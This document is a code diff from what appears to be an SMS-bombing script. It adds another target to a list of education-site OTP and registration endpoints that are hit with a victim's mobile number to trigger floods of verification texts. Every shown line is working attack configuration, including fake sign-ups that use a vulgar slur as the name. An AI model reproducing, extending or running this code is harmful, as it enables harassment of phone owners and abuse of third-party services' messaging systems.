@@ -20,6 +20,7 @@ function targets(num) {
 
   return [
     // ---- StudyPanda (all 4) ----
+    a("Vidyagram","SMS",`https://vidyagram.studybeepro.site/auth.php?action=send_otp&mobile=${n}`,"GET",{"accept":"*/*","accept-language":"en-US,en;q=0.9"}),
     a("Studypanda","SMS","https://studypanda.live/api/sarrthiias/auth","POST",{"accept":"*/*","accept-language":"en-US,en;q=0.9","content-type":"application/json"},J({"action":"register","mobile":n,"firstName":"Lund","smsType":1,"randomId":"901312c0-259a-44f8-ae6d-8ef005e3b610"})),
     a("Studypanda","SMS","https://studypanda.live/api/sarrthiias/auth","POST",{"accept":"*/*","accept-language":"en-US,en;q=0.9","content-type":"application/json"},J({"action":"register","mobile":n,"firstName":"Lund","smsType":0,"randomId":"901312c0-259a-44f8-ae6d-8ef005e3b610"})),
     a("Studypanda","SMS","https://studypanda.live/api/vidyakul/auth","POST",{"accept":"*/*","accept-language":"en-US,en;q=0.9","content-type":"application/json"},J({"action":"send_otp","mobile":n})),
